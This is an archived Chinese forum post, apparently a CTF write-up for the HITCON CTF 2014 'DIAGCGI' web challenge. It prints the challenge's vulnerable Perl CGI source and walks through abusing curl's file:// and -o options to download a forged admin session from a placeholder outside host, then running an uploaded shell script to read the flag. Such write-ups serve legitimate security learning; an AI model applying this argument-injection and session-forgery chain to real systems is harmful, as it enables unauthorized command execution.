@@ -1,0 +1,421 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>HITCON CTF 2014 DIAGCGI Writeup</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>HITCON CTF 2014 DIAGCGI Writeup</h1>
+
+<div class="meta">
+
+作者：hang333
+
+<br>
+
+发布时间：2014-08-18 22:01:08
+
+<br>
+
+浏览：9663
+
+&nbsp;&nbsp;
+
+评论：16
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">HITCON CTF 2014 DIAGCGI Writeup</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2014-08-18 22:01:08</span>
+<span class="meta_comments"><a href="articles-27689.html#comments">16</a></span>
+                        <span class="meta_author"><a href="members-profile-6240.html" title="hang333" rel="author" class="article-meta-data"><i class="fa fa-user"></i>hang333</a></span>
+                        <span class="meta_eyes">9663</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">星期6到星期一，为时三天的CTF<br>
+我们共得到了206分，获得了第207名的佳绩 （误####<br>
+这是题目DIAGCGI 的Writeup~ (WEB)<br>
+先来张截图<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1408/1408182140168a4d6b0ae3639d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1408/1408182140168a4d6b0ae3639d.jpg" class="size-full visible animated" width="480px"></a></div><br>
+可以看到有ping, traceroute, 和 curl的选项<br>
+大家应该看得出这是命令执行吧<br>
+但是，这并行不通<br>
+当你输入 127.0.0.1 || dir 或 127.0.0.1 &amp;&amp; dir 试图注入命令时，|| 和 &amp;&amp;会被过滤掉。<br>
+当时没想到curl可以使用file:/// 来读取文件<br>
+知道有个小伙伴想到了，并告诉我，才开始有进展....<br>
+一般上，默认的cgi-bin位置都在 /usr/lib/cgi-bin/<br>
+所以输入 file:///usr/lib/cgi-bin/dana-na.cgi 然后按curl (忘了说, dana-na.cgi 是路径(在网址中有的))<br>
+即可看到源码<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1408/1408182144833eb9c9a70f10f2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1408/1408182144833eb9c9a70f10f2.jpg" class="size-full visible animated" width="480px"></a></div><br>
+在这里我把源码贴出来<div id="code0"><pre><code>#!/usr/bin/perl -w<br>
+<br>
+use CGI;<br>
+use Digest::MD5 qw(md5_hex);<br>
+<br>
+$cgi = new CGI;<br>
+$SESSDIR = "/tmp/";<br>
+$sessfile = $cgi-&gt;cookie("diagsess");<br>
+$arg0 = $cgi-&gt;param("arg");<br>
+$action = $cgi-&gt;param("action");<br>
+$arg = &amp;safestr($arg0);<br>
+<br>
+if (! defined($sessfile) )<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if ( md5_hex($cgi-&gt;param("sechash")) =~ /^000000000000.*$/)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $sesshash{'user'} = 'admin';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; else<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $sesshash{'user'}&nbsp;&nbsp;= 'guest';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $sesshash{'ip'} = &amp;get_ip;<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $diagsess = md5_hex( $sesshash{'user'} . '|||' . $sesshash{'ip'} );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $cookie = "diagsess=$diagsess;";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &amp;write_session;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; print $cgi-&gt;header(-cookie =&gt; $cookie,<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; -expires =&gt; 'Mon, 01 Jan 1999 00:00:00 GMT',<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; -'cache-control' =&gt; 'no-cache',<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; -pragma =&gt; 'no-cache',-'location'=&gt; 'dana-na.cgi?sechash=' );<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; exit 0;<br>
+}<br>
+else<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; print $cgi-&gt;header();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &amp;read_session;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &amp;print_menu;<br>
+}<br>
+if (defined ($action) &amp;&amp; length($action)&gt;0)<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if ($action =~ /^print_session$/)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &amp;print_session;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit 0;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if ($action =~ /^curl$/)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &amp;curl($arg);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit 0;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if ($action =~ /^ping$/ )<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &amp;ping($arg);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit 0;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if ($action =~ /^traceroute$/)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &amp;traceroute ($arg);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit 0;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if ($action =~ /^shell$/)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &amp;shell($arg);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; exit 0;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+}<br>
+<br>
+sub curl<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $host = shift;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; print "&lt;pre&gt;&lt;textarea rows=24 cols=80&gt;";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if (defined($host) &amp;&amp; length($host)&gt;1)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; open(GG,"/usr/bin/curl -s $host |") and do<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; while(&lt;GG&gt;)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; print;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}<br>
+<br>
+sub ping<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; my $host = shift;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; print "&lt;pre&gt;";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(defined($host) &amp;&amp; length($host)&gt;1)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; open(GG,"/bin/ping -c3 $host |") and do <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; while(&lt;GG&gt;)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; print;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; close GG;<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}<br>
+<br>
+sub traceroute <br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; my $host = shift;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; print "&lt;pre&gt;";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(defined($host) &amp;&amp; length($host)&gt;1)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; open(GG,"/usr/sbin/traceroute -d -n -w 5 $host |") and do<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; while(&lt;GG&gt;)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; print;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; };<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; close GG;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}<br>
+<br>
+sub read_session<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; undef %sesshash;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(! -f "$SESSDIR/$sessfile")<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; print "session error!";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; open(GG, "$SESSDIR/$sessfile") and do {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; while (&lt;GG&gt;) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; eval($_);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; close GG;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; };<br>
+}<br>
+<br>
+sub write_session<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; open(GG, "&gt;$SESSDIR/$diagsess") and do<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; foreach (sort keys %sesshash)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; print GG "\$sesshash{'$_'} = '$sesshash{$_}';\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; };<br>
+&nbsp; &nbsp; &nbsp; &nbsp; close GG;<br>
+}<br>
+<br>
+sub print_session<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; foreach (sort keys %sesshash) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; print "$_=$sesshash{$_}\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}<br>
+<br>
+sub shell<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $cmd = shift;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; print "&lt;pre&gt;";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if (&nbsp;&nbsp;$sesshash{'user'} eq 'admin' ) <br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; open(GG, "$cmd |") and do<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; print;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; };<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; else<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; print "sorry $sesshash{'user'}! you're not admin!\n";<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+}<br>
+<br>
+sub print_menu<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $arg0 =~ s/\&lt;/\&lt;\;/g;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; open(GG,"cat menu.html |") and do<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; while(&lt;GG&gt;)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $_ =~ s/\%\%arg\%\%/$arg0/g;&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; print $_;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; close GG;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; };<br>
+}<br>
+<br>
+sub get_ip<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $h1 = $ENV{'REMOTE_ADDR'};<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $h2 = $ENV{'HTTP_CLIENT_IP'};<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $h3 = $ENV{'HTTP_X_FORWARDED_FOR'};<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if (length($h3)&gt;0)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return $h3;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; elsif (length($h2)&gt;0)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return $h2;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; else<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return $h1;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return "UNKNOWN";<br>
+}<br>
+<br>
+sub safestr<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; my $str = shift;<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $str =~&nbsp;&nbsp;s/([;&lt;&gt;\*\|`&amp;\$!#\(\)\[\]\{\}:'"])/\\$1/g;;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return $str;<br>
+<br>
+}</code></pre></div>是perl的源码，过后看到,html中有个被注释了的输入按钮,名为shell，我想那应该是执行命令吧<br>
+但是会显示这个.<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1408/1408182145ac6ea3a5c21fd883.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1408/1408182145ac6ea3a5c21fd883.jpg" class="size-full visible animated" width="480px"></a></div><br>
+问题出现在这段代码<div id="code1"><pre><code>if (! defined($sessfile) )<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if ( md5_hex($cgi-&gt;param("sechash")) =~ /^000000000000.*$/)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $sesshash{'user'} = 'admin';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; else<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $sesshash{'user'}&nbsp;&nbsp;= 'guest';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $sesshash{'ip'} = &amp;get_ip;<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $diagsess = md5_hex( $sesshash{'user'} . '|||' . $sesshash{'ip'} );<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $cookie = "diagsess=$diagsess;";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &amp;write_session;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; print $cgi-&gt;header(-cookie =&gt; $cookie,<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; -expires =&gt; 'Mon, 01 Jan 1999 00:00:00 GMT',<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; -'cache-control' =&gt; 'no-cache',<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; -pragma =&gt; 'no-cache',-'location'=&gt; 'dana-na.cgi?sechash=' );<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; exit 0;<br>
+}</code></pre></div>但是我笨笨地纠结在 sechash那边...<br>
+后来想到 因为过滤代码 （如下） 没有过滤 -o 之类的东西，而curl可以把下载的文件内容输出成档案，所以可以伪造个session。<div id="code2"><pre><code>sub safestr<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; my $str = shift;<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $str =~&nbsp;&nbsp;s/([;&lt;&gt;\*\|`&amp;\$!#\(\)\[\]\{\}:'"])/\\$1/g;;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; return $str;<br>
+<br>
+}</code></pre></div>session的格式是这样的<div id="code3"><pre><code>$sesshash{'ip'} = '218.111.2.93';<br>
+$sesshash{'user'} = 'guest';</code></pre></div>而session的文件名则存在cookie中的 diagsess<br>
+然后我在一些托管网站，输入以下代码<div id="code4"><pre><code>$sesshash{'ip'} = '218.111.2.93';<br>
+$sesshash{'user'} = 'admin';</code></pre></div>把guest改成了admin<br>
+然后输入 <a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fxxx.xxx%2Fxxxx.txt" target="_blank">http://xxx.xxx/xxxx.txt</a> -o /tmp/aaa.sess (因为存session的路径在tmp所以输入在tmp,而且过后发现，只有tmp我才可以写入文件)<br>
+然后按curl<br>
+成功把档案输入到 /tmp/aaa.sess了<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1408/1408182152f40ac2c436a8400f.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1408/1408182152f40ac2c436a8400f.jpg" class="size-full visible animated" width="480px"></a></div><br>
+然后把cookie中的diagsess字段换成aaa.sess即可<br>
+然后就可以执行命令了，<br>
+但是执行命令不会有任何回显<br>
+所以想到 ls -l /tmp/ &gt; /tmp/aaa.txt<br>
+但是 &gt; 被过滤了，同样的方法,把脚本放在托管，然后输入文件<br>
+过后执行 sh /tmp/aaa.sh<br>
+然后用curl读取 /tmp/aaa.txt<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1408/140818215711a73401f384c869.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1408/140818215711a73401f384c869.jpg" class="size-full visible animated" width="480px"></a></div><br>
+过后发现大牛留下来的 读key脚本<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1408/1408182159282d3bdc78222720.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1408/1408182159282d3bdc78222720.jpg" class="size-full visible animated" width="480px"></a></div><br>
+执行这个后读取，拿到flag : HITCON{a755be06b165ed8fc4710d3544fce942}<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1408/1408182200f4c4363fcec61a4e.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1408/1408182200f4c4363fcec61a4e.jpg" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+我写得有点不好，大牛不要喷我... （这文章我可能写得很难看懂...</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="CTF-articles.html">CTF交流</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/62/40_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6240.html"><span>hang333</span></a><span class="posts">55篇文章</span><span class="posts">1452篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                        <a href="http://weibo.com/BadCatWooyun" target="_blank"></a><li><a href="http://weibo.com/BadCatWooyun" target="_blank"><img src="/images/share/ico_qqweibo.png" alt="http://weibo.com/BadCatWooyun" style="vertical-align:text-top;"></a></li>        </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
